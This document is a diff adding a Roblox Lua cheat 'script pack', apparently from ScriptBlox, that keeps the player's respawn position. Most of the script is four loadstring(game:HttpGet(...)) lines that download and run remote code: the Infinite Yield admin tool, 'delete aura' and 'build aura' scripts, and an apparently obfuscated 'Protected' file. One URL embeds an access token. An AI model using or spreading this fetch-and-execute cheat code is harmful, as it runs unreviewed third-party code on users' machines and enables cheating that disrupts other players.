@@ -1,0 +1,41 @@
+--[[
+	WARNING: Heads up! This script has not been verified by ScriptBlox. Use at your own risk!
+]]
+
+-- // Load message
+pcall(function()
+    game.StarterGui:SetCore("SendNotification", {
+        Title = "Hello!",
+        Text = "I play the chosen one a lot, my user is “ElevenTwentyNinePM, say hi if you see me!",
+        Duration = 5
+    })
+end)
+
+print("[Script Pack] Loaded successfully.")
+
+local player = game.Players.LocalPlayer
+local lastCFrame = nil
+
+player.CharacterRemoving:Connect(function(character)
+    local hrp = character:FindFirstChild("HumanoidRootPart")
+    if hrp then
+        lastCFrame = hrp.CFrame
+    end
+end)
+
+player.CharacterAdded:Connect(function(character)
+    local hrp = character:WaitForChild("HumanoidRootPart")
+    if lastCFrame then
+        hrp.CFrame = lastCFrame
+    end
+end) -- respawn at same spot
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"))() -- inf yield
+
+loadstring(game:HttpGet("https://rawscripts.net/raw/The-Chosen-One-Extra-Stuff-18127"))() -- delete aura 
+wait(1)
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/wilburhenderson702-max/boom/refs/heads/main/zte%20hub%20fix?token=GHSAT0AAAAAADU7NUSR5PHZ54RMAGGM7D7W2MGXSLQ"))()  -- Antis
+
+wait(1)
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Adam3mka/The-chosen-one-lukaku/refs/heads/main/Protected_6361979247750901.txt"))() -- anti vamp + build aura
